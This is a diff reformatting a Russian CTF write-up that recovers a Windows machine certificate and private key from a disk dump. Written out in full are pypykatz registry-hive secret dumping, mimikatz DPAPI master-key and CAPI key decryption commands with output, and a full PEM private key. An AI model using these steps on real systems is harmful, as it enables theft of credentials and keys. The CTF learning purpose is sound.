@@ -1,4 +1,5 @@
 Ключ:
+```
 -----BEGIN PRIVATE KEY-----
 MIIJRAIBADANBgkqhkiG9w0BAQEFAASCCS4wggkqAgEAAoICAQDWBoSI50Tspp0/
 Tud+Gn2IZNIKufP0QEdn/1+1ixOAXQEZwqwstUjVsKmy345DcizPHC1BI2CpddZI
@@ -51,8 +52,9 @@ q/73QfEsTspeB3KU42oOilrgOAskbE31vjZSUzAqoSSAe4g20E8tEZRYqt53/RLh
 avKVotzkAzhaf/OC+/7/NwgOr2NVCHegsxZa0SrZMhD4ILgKDWB0QjL+5ab2oHjB
 cnfbssQPP7oCQDoIXDzYjN2L5PM4zmiI
 -----END PRIVATE KEY-----
-
+```
 Сертификат
+```
 Certificate:
     Data:
         Version: 1 (0x0)
@@ -135,9 +137,10 @@ Certificate:
         95:17:7b:cc:ed:c2:02:76:bd:3f:ed:8c:64:c6:21:75:21:2e:
         74:96:f5:79:08:0e:da:c3:37:26:1c:93:4d:e2:c1:1b:f0:34:
         f6:bd:49:0d:53:80:67:e3
-
+```
 Полное решение:
 В первую очередь с помощью pypykatz собираю информацию из кустов system, sam, software и security
+```
 pypykatz registry SYSTEM --sam SAM --security SECURITY --software SOFTWARE
 ============== SYSTEM hive secrets ==============
 CurrentControlSet: ControlSet001
@@ -183,11 +186,14 @@ Secret:
 default_logon_user: None
 default_logon_domain: None
 default_logon_password: None
-
+```
 
 Из вывода виден актуальный machine key
+```
 a0e9a91ca5fd7a82473c11e002ab613bad8c906e
+```
 После этого перехожу в mimikatz
+```
 mimikatz # dpapi::masterkey /in:"\\host.lan\Data\SSD\ctf\inter\machine-cert-dump\Windows\System32\Microsoft\Protect\S-1-5-18\340bc26b-934e-4c87-b3fd-a876b3233d3e" /system:a0e9a91ca5fd7a82473c11e002ab613bad8c906e
 MASTERKEYS
   dwVersion          : 00000002 - 2
@@ -293,7 +299,8 @@ KEY (capi)
     pbSign             : 2d7fd750f43324b03a79a3cb164b49db937d7215adc9ebbbb0b9e1473b007877c1a3a56493faef66e54433b242426f956ef988e37afbc424896b3f8339656fd2
 
  guidMasterKey      : {c6859e4a-bfd8-46bf-86e7-2574c4b59eb2} -> следовательно надо получить мастер кей для этого файла
-
+```
+```
 dpapi::masterkey /in:\\host.lan\Data\SSD\ctf\inter\machine-cert-dump\Windows\System32\Microsoft\Protect\S-1-5-18\c6859e4a-bfd8-46bf-86e7-2574c4b59eb2 /system:a0e9a91ca5fd7a82473c11e002ab613bad8c906e
 MASTERKEYS
   dwVersion          : 00000002 - 2
@@ -331,8 +338,9 @@ SID detected in path but not relevant, can be forced with /sid:S-1-...
 [masterkey] with DPAPI_SYSTEM: a0e9a91ca5fd7a82473c11e002ab613bad8c906e
   key : 43d0f1e158b63d8e5e992cb886a142bdce9f7c0404417f39699e7f53e73183f7bbf090a918bde8cb1c9821dac4094f5a2c2ad18e0642d4c0667a7f5c9b2d81a7
   sha1: fd6f2caca06b207c4c56272d9c47a66a7c44b1c4
-
+```
 В итоге сохраняю ключ себе
+```
 dpapi::capi /in:"\\host.lan\Data\SSD\ctf\inter\machine-cert-dump\ProgramData\Microsoft\Crypto\RSA\MachineKeys\fc58e716dd94cece30c087d4db914620_e1d345bd-ebc1-4d50-8b78-3f3e787e0953" /masterkey:fd6f2caca06b207c4c56272d9c47a66a7c44b1c4
 
 И преобразую его
@@ -394,8 +402,9 @@ avKVotzkAzhaf/OC+/7/NwgOr2NVCHegsxZa0SrZMhD4ILgKDWB0QjL+5ab2oHjB
 cnfbssQPP7oCQDoIXDzYjN2L5PM4zmiI
 -----END PRIVATE KEY-----
 
-
+```
 После этого через regedit испортирую себе blob сертификата:
+```
 cat sert_gryaz.reg 
 ��Windows Registry Editor Version 5.00
 
@@ -472,10 +481,11 @@ cat sert_gryaz.reg
   ba,58,cf,68,d5,71,63,95,17,7b,cc,ed,c2,02,76,bd,3f,ed,8c,64,c6,21,75,21,2e,\
   74,96,f5,79,08,0e,da,c3,37,26,1c,93,4d,e2,c1,1b,f0,34,f6,bd,49,0d,53,80,67,\
   e3
-
+```
 Далее использую питоновский скрипт, чтобы распарсить этот файл
-
+```
 cat rez.py
+```
 ```
 import re
 
@@ -517,6 +527,7 @@ for i in range(len(hexbytes)-4):
         break
 ```
 После этого получаю сертификат
+```
 openssl x509 -inform DER -in cert.der -text -noout
 Certificate:
     Data:
@@ -600,3 +611,4 @@ Certificate:
         95:17:7b:cc:ed:c2:02:76:bd:3f:ed:8c:64:c6:21:75:21:2e:
         74:96:f5:79:08:0e:da:c3:37:26:1c:93:4d:e2:c1:1b:f0:34:
         f6:bd:49:0d:53:80:67:e3
+```
